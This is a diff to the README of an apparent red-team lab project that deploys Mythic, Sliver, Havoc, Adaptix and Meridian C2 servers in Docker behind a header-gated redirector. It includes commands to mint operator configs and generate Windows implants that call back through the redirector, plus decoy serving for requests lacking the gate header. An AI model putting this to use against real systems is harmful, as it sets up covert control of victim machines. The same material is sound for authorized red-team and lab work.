@@ -3,9 +3,10 @@
 ## Overview
 
 C2Stack is deployed as Docker containers: a header-aware **redirector** in front of the
-**Mythic**, **Sliver**, and **Havoc** C2 frameworks, with your existing **Kali VM** as
-the operator workstation. This collapses the old two-VM / two-network design into
-containers while keeping the core workflow intact.
+**Mythic**, **Sliver**, **Havoc**, **Adaptix**, and **Meridian** C2 frameworks, plus the
+integrated **Flight Control** portal, with your existing **Kali VM** as the operator
+workstation (or the optional containerized Kali overlay). This collapses the old
+two-VM / two-network design into containers while keeping the core workflow intact.
 
 The operator workflow and C2 workflow are unchanged — only the infrastructure changed
 from VMs to containers.
@@ -209,19 +210,19 @@ implants.
 ```powershell
 # Windows (Docker Desktop)
 cd C2Stack\Docker
-.\docker-bootstrap.ps1               # redirector + sliver + havoc (default)
+.\docker-bootstrap.ps1               # redirector + meridian + sliver + havoc + portal (default)
 .\docker-bootstrap.ps1 -Mythic       # also bring up Mythic
 .\docker-bootstrap.ps1 -Adaptix      # also bring up Adaptix (builds from source)
-.\docker-bootstrap.ps1 -All          # all four frameworks
+.\docker-bootstrap.ps1 -All          # all five frameworks + portal
 ```
 
 ```bash
 # Linux/macOS
 cd C2Stack/Docker
-./docker-bootstrap.sh                # redirector + sliver + havoc (default)
+./docker-bootstrap.sh                # redirector + meridian + sliver + havoc + portal (default)
 ./docker-bootstrap.sh --mythic       # also bring up Mythic
 ./docker-bootstrap.sh --adaptix      # also bring up Adaptix (builds from source)
-./docker-bootstrap.sh --all          # all four frameworks
+./docker-bootstrap.sh --all          # all five frameworks + portal
 ```
 
 The bootstrap generates per-deployment Havoc, Adaptix, Mythic admin/database/
@@ -264,9 +265,10 @@ images and the named volumes were intact. Re-verified after boot:
   (`whoami` round-trip on a Windows host implant), and the DNS transport proven
   (chunked TXT over UDP 5353 in-container via host port 15353). All Go unit tests pass.
 - **Sliver** — v1.7.7 (SHA256-pinned), bootstrap at container start mints the
-  `cadre` operator config and creates the HTTP listener (bind :80,
-  RootPath `/cloud/storage/objects`) — verified live: with-header requests hit the
-  listener, decoy without header. Full garble `generate` proven on v1.7.7 (47s build);
+  `cadre` operator config and creates the HTTP listener (bind :80; v1.7.7 has no
+  `--rootpath` flag and the server serves a catch-all route, so no root-path
+  configuration is needed or possible) — verified live: path-only Sliver requests
+  hit the listener, decoy without the matching prefix. Full garble `generate` proven on v1.7.7 (47s build);
   headless generation works: `sliver-client console --rc gen.rc` where the rc file
   contains `generate --http <C2STACK_IP>:80 --os windows --arch amd64 --name X` + `exit`.
 - **Havoc** — v0.7 teamserver with the C2Stack HTTP listener in the profile template
@@ -304,9 +306,9 @@ images and the named volumes were intact. Re-verified after boot:
 - Mythic REST: `http://<redirector-host>:7443` (JWT via `POST /auth`, webhooks under
   `/api/v1.4`) — enable `--profile mythic`.
 - Sliver operator: connect `sliver-client` to `<host-ip>:31337` with the operator config
-  minted at container start (name `cadre`: `docker exec c2stack-sliver-1 sh -c "sliver-server
-  operator --name cadre --lhost 127.0.0.1 -p 31337 -s /tmp/cadre.op.cfg -P all"` then
-  import+console on the Kali box).
+  pre-minted at container start as `/tmp/cadre.op.cfg` (name `cadre`):
+  `docker cp c2stack-sliver-1:/tmp/cadre.op.cfg ./cadre.op.cfg`, then import and
+  open a console with `sliver-client` on the Kali box.
 - Havoc teamserver: `<host-ip>:40056`.
 - Adaptix operator: Qt GUI client → `<host-ip>:4321` (enable `--profile adaptix`).
 
@@ -321,7 +323,7 @@ the rest are created from the operator consoles:
   then runs the HTTP listener on the explicit container IPv4 `:80`
   (`--lhost` must never be `0.0.0.0` — that binds `[::]`-only and refuses
   IPv4) with `--website edge`. Payloads are generated with
-  `generate session --http <redirector-host>:80/cloud/storage/objects ...`
+  `generate --http <redirector-host>:80/cloud/storage/objects ...`
   so they call back through the redirector. The implant sends no custom
   headers, so the redirector matches this route on path alone
   (`SLIVER_HEADER_GATE=off`).
@@ -346,7 +348,7 @@ the rest are created from the operator consoles:
 
 | Variable | Default | Used for |
 |---|---|---|
-| `VICTIM_REDIRECTOR_IP` | `192.168.100.1` | Victim-facing redirector IP used by portal stagers, payload callbacks and the rendered Havoc profile. **Portal scope** — settable in the Lab Config tab without a recreate |
+| `VICTIM_REDIRECTOR_IP` | `192.168.100.1` | Victim-facing redirector IP used by portal stagers, payload callbacks and the rendered Havoc profile. **Portal scope** for stagers, but it also bakes into `havoc.yaotl` `Hosts`: after changing it, press **Render config for the stack** and restart `havoc` for new Havoc Demon builds |
 | `REDIRECTOR_HTTP_PORT` | `80` | Published redirector port |
 | `C2_HEADER_NAME` / `C2_HEADER_VALUE` | `X-Request-ID` / `cadre-c2` | Redirector gate header (+ Meridian backend gate) |
 | `MERIDIAN_REQUIRE_HEADER_NAME/VALUE` | (same as C2 header) | Meridian backend header gate (unset = disabled) |
